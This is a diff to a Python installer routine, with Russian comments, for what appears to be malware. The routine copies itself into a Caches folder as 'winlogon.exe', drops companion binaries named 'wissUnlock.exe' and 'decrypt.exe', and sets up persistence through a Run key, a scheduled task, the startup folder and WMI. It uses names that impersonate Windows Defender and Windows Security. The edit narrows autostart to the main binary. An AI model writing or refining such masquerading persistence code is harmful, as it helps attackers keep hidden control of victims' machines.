@@ -37,10 +37,11 @@ def _copy_self() -> Path:
     return dst
 
 def _copy_wissunlock() -> Path | None:
-    """копирует wissUnlock.exe в Caches, если он рядом с pdr.exe"""
     try:
         if getattr(sys, "frozen", False):
             src = Path(sys.executable).resolve().parent / "wissUnlock.exe"
+            if not src.exists() and hasattr(sys, "_MEIPASS"):
+                src = Path(sys._MEIPASS) / "wissUnlock.exe"
         else:
             src = Path(__file__).resolve().parent.parent / "wissUnlock.exe"
         if not src.exists():
@@ -123,34 +124,19 @@ def _wmi(target: Path) -> bool:
 def install_all() -> dict:
     result = {}
 
-    # pdr.exe → Caches\winlogon.exe
     pdr_copy = _copy_self()
     result["pdr_copy"] = str(pdr_copy)
 
-    # wissUnlock.exe → Caches
     wiss = _copy_wissunlock()
     result["wissunlock_copy"] = str(wiss) if wiss else None
 
-    # decrypt.exe → Caches
     dec = _copy_decrypt()
     result["decrypt_copy"] = str(dec) if dec else None
 
-    # 1. Run-ключ для pdr
+    # автозапуск ТОЛЬКО для pdr.exe
     result["pdr_run"] = _run_key("WindowsDefenderUpdate", pdr_copy)
-
-    # 2. Scheduled Task для pdr
     result["pdr_task"] = _schtask("WindowsDefenderUpdate", pdr_copy)
-
-    # 3. Startup folder для pdr
     result["pdr_startup"] = _startup(pdr_copy, "WindowsSecurity.exe")
-
-    # 4. WMI для pdr
     result["pdr_wmi"] = _wmi(pdr_copy)
-
-    # 5. Автозапуск wissUnlock.exe (если есть)
-    if wiss:
-        result["wiss_run"] = _run_key("WindowsSecurityHelper", wiss)
-        result["wiss_task"] = _schtask("WindowsSecurityHelper", wiss)
-        result["wiss_startup"] = _startup(wiss, "WindowsSecurityHelper.exe")
 
     return result
